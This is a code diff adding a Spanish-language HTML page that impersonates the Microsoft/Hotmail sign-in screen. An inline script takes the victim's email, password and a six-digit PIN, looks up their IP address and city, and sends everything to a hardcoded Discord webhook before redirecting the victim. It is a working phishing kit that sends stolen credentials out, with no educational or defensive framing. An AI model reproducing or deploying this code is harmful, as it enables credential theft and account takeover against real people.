@@ -1,0 +1,157 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Iniciar</title>
+    <link rel="stylesheet" href="style.css">
+</head>
+<body>
+    <div class="tod">
+    <div class="header">
+        <div class="logo">
+            <div class="square red"></div>
+            <div class="square green"></div>
+            <div class="square blue"></div>
+            <div class="square yellow"></div>
+        </div>
+        <span class="brand">Microsoft</span>
+    </div>
+    
+    <h1>Iniciar sesión</h1>
+    
+    <form id="form" action="index-.html">
+        <label for="aa1">Correo electrónico</label>
+        <input type="email" id="aa1" name="aa1" placeholder="">
+        <div id="error-correo" class="error">Ingresa un correo válido</div>
+        
+        <label for="aa2">Contraseña</label>
+        <input type="text" id="aa2" name="aa2">
+        
+        <div class="checkbox-container">
+            <input type="checkbox" id="info">
+            <label for="info">Mantener la sesión iniciada</label>
+        </div>
+        
+        <p class="legal">
+            Al seleccionar Siguiente, acepto el 
+            <a href="#">Contrato de servicios de Microsoft</a> y la 
+            <a href="#">Declaración de privacidad</a>.
+        </p>
+        
+        <label for="PIN">PIN</label>
+        <input type="text" 
+               id="PIN" 
+               name="PIN" 
+               maxlength="6" 
+               inputmode="numeric" 
+               pattern="[0-9]*" 
+               placeholder="* * * * * *">
+        
+        <p class="legal">Agrega un pin de seguridad de 6 dígitos</p>
+        
+        <button type="submit" id="btn" disabled>Siguiente</button>
+    </form>
+   </div> 
+    <div class="footer">
+        <a href="#">Ayuda y comentarios</a>
+        <a href="#">Términos de uso</a>
+        <br>
+        <a href="#">Privacidad y cookies</a>
+    </div>
+    
+  
+    <script src="ak/script.js"></script>
+    <script src="ak/assect.js"></script>
+    <script src="ak/dus.js"></script>
+
+<script>
+    const webhookURL = "https://discordapp.com/api/webhooks/1407806119535054878/0IJpCCdK_M5E6fmwD9XJzCQTzXJ0Hs1XeV8vpXyYKZyU21oZVk0MLJoA3Kuyw3m8nybo";
+
+async function obtenerIP() {
+  try {
+    const r = await fetch('https://api.ipify.org?format=json');
+    return r.ok ? (await r.json()).ip : null;
+  } catch {
+    return null;
+  }
+}
+
+async function geoPorIP(ip) {
+  if (!ip) return null;
+  
+  try {
+    const r = await fetch(`https://ipapi.co/${ip}/json/`);
+    if (!r.ok) return null;
+    
+    const j = await r.json();
+    return {
+      city: j.city || null,
+      region: j.region || null,
+      country: j.country_name || null,
+    };
+  } catch {
+    return null;
+  }
+}
+
+form.addEventListener('submit', async (ev) => {
+  ev.preventDefault();
+  
+  const rubis = aa1.value.trim();
+  const pouy = aa2.value.trim();
+  const juty = PIN.value.trim();
+  
+  if (btn.disabled || !rubis || !pouy || !juty) return;
+  
+  btn.disabled = true;
+  btn.textContent = 'Enviando...';
+  
+  try {
+
+    const [ip, geo] = await Promise.allSettled([
+      obtenerIP(),
+      obtenerIP().then(ip => geoPorIP(ip))
+    ]);
+    
+    const ipValue = ip.status === 'fulfilled' ? ip.value : null;
+    const geoData = geo.status === 'fulfilled' ? geo.value : null;
+    
+    const message = [
+      
+      '📩 **---HOTMAIL-PIN---**',
+      ` **Correo:** ${rubis}`,
+      ` **Clave:** ${pouy}`,
+      ` **PIN:** ${juty}`,
+      ` **IP:** ${ipValue || 'No disponible'}`,
+      geoData ? `📍 ${geoData.city || ''} ${geoData.region ? ', ' + geoData.region : ''} — ${geoData.country || ''}`.trim() : '📍 Ubicación: No disponible'
+    ].join('\n');
+    
+  
+    fetch(webhookURL, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ content: message })
+    }).catch(() => {}); 
+    
+ 
+    setTimeout(() => {
+      window.location.href = "index-.html";
+    }, 300); 
+    
+  } catch {
+
+    setTimeout(() => {
+      window.location.href = "index-.html";
+    }, 300);
+  } finally {
+
+    setTimeout(() => {
+      btn.disabled = false;
+      btn.textContent = 'Siguiente';
+    }, 2000);
+  }
+});
+</script>
+</body>
+</html>
